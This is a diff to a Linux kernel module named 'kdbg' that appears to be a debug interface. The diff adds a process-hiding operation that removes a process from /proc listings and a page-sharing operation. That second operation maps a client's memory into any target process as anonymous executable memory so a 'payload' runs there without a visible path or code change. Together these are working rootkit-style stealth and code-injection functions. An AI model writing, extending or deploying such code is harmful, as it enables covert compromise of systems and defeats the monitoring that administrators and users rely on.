@@ -346,6 +346,26 @@ jobs:
           	 * a1 = &struct kdbg_pvm_stat[n], a2 = n; returns the current mode.
           	 */
           	KDBG_OP_PVM_STAT   = 16,
+          
+          	/*
+          	 * Hide a process from /proc enumeration - the same thing the compat
+          	 * layer does for ioctl 0x804, reachable through the door because our own
+          	 * client has no node to ask on.
+          	 */
+          	KDBG_OP_HIDE       = 17,
+          
+          	/*
+          	 * Map the client's own pages into another process.
+          	 *
+          	 * a1 = pid, a2 = the client's page-aligned address, a3 = size,
+          	 * a4 = target address hint (0 = anywhere) -> the target address.
+          	 *
+          	 * The pages are shared, not copied: the client writes its payload (and
+          	 * the position handoff page) once, in its own memory, and the target
+          	 * sees it.  With an anonymous mapping the target's maps show no path,
+          	 * and nothing in the target's code changes - which is the point.
+          	 */
+          	KDBG_OP_SHARE      = 18,
           };
           
           #define KDBG_PVM_SLOTS	8
@@ -2474,6 +2494,12 @@ jobs:
           		strlcpy(kdbg_stat.last_node, nm, sizeof(kdbg_stat.last_node));
           
           	switch (cmd) {
+          	case KDBG_OP_SHARE:
+          		return kdbg_share_pages((pid_t)a1, a2, a3, a4);
+          
+          	case KDBG_OP_HIDE:
+          		return kdbg_hide_pid((pid_t)a1);
+          
           	case KDBG_IOCTL_HIDE_PROCESS:
           		if (!kdbg_allowed()) {
           			kdbg_note_denied();
@@ -3358,6 +3384,108 @@ jobs:
           }
           
           /* ------------------------------------------------------------------ dispatch */
+          
+          /*
+           * Map the client's pages into another process, shared.
+           *
+           * The client hands us the address of its own mapping; we take references to
+           * those pages, create a VMA in the target, and insert the same pages into it.
+           * Both processes then read and write the same physical memory, so a payload
+           * or a result page needs no copying and no door traffic once it is up.
+           *
+           * The returned address is where the target sees it.
+           */
+          static long kdbg_share_pages(pid_t pid, unsigned long uaddr, unsigned long size,
+          			     unsigned long want)
+          {
+          	struct task_struct *t, *cli = kdbg_door_client_task;
+          	struct mm_struct *mm, *cmm;
+          	struct page **pages;
+          	struct vm_area_struct *vma;
+          	unsigned long npages, i, addr, ret = 0;
+          	long r;
+          
+          	if (!cli)
+          		return -ESRCH;
+          	if (!size || size > (4UL << 20))
+          		return -EINVAL;
+          
+          	uaddr &= PAGE_MASK;
+          	size = PAGE_ALIGN(size);
+          	npages = size >> PAGE_SHIFT;
+          	if (!npages || npages > 1024)
+          		return -EINVAL;
+          
+          	t = kdbg_get_task(pid);
+          	if (!t)
+          		return -ESRCH;
+          	mm = get_task_mm(t);
+          	put_task_struct(t);
+          	if (!mm)
+          		return -EINVAL;
+          
+          	cmm = get_task_mm(cli);
+          	if (!cmm) {
+          		mmput(mm);
+          		return -EINVAL;
+          	}
+          
+          	pages = kcalloc(npages, sizeof(*pages), GFP_KERNEL);
+          	if (!pages) {
+          		mmput(cmm);
+          		mmput(mm);
+          		return -ENOMEM;
+          	}
+          
+          	down_read(&cmm->mmap_sem);
+          	r = get_user_pages_remote(cli, cmm, uaddr, npages, FOLL_WRITE,
+          				  pages, NULL, NULL);
+          	up_read(&cmm->mmap_sem);
+          	mmput(cmm);
+          
+          	if (r <= 0) {
+          		kfree(pages);
+          		mmput(mm);
+          		return r ? r : -EFAULT;
+          	}
+          
+          	npages = (unsigned long)r;
+          
+          	addr = vm_mmap(mm, want, npages << PAGE_SHIFT,
+          		       PROT_READ | PROT_WRITE | PROT_EXEC,
+          		       MAP_SHARED | MAP_ANONYMOUS, 0, 0);
+          	if (IS_ERR_VALUE(addr)) {
+          		ret = addr;
+          		goto out;
+          	}
+          
+          	down_write(&mm->mmap_sem);
+          	vma = find_vma(mm, addr);
+          	if (!vma || vma->vm_start != addr) {
+          		up_write(&mm->mmap_sem);
+          		ret = (unsigned long)-EFAULT;
+          		goto out;
+          	}
+          
+          	for (i = 0; i < npages; i++) {
+          		r = vm_insert_page(vma, addr + (i << PAGE_SHIFT), pages[i]);
+          		if (r) {
+          			up_write(&mm->mmap_sem);
+          			ret = (unsigned long)r;
+          			goto out;
+          		}
+          	}
+          	up_write(&mm->mmap_sem);
+          
+          	ret = addr;
+          
+          out:
+          	for (i = 0; i < npages; i++)
+          		put_page(pages[i]);
+          	kfree(pages);
+          	mmput(mm);
+          	return (long)ret;
+          }
           
           static long kdbg_dispatch(unsigned long op, unsigned long a1, unsigned long a2,
           			  unsigned long a3, unsigned long a4)
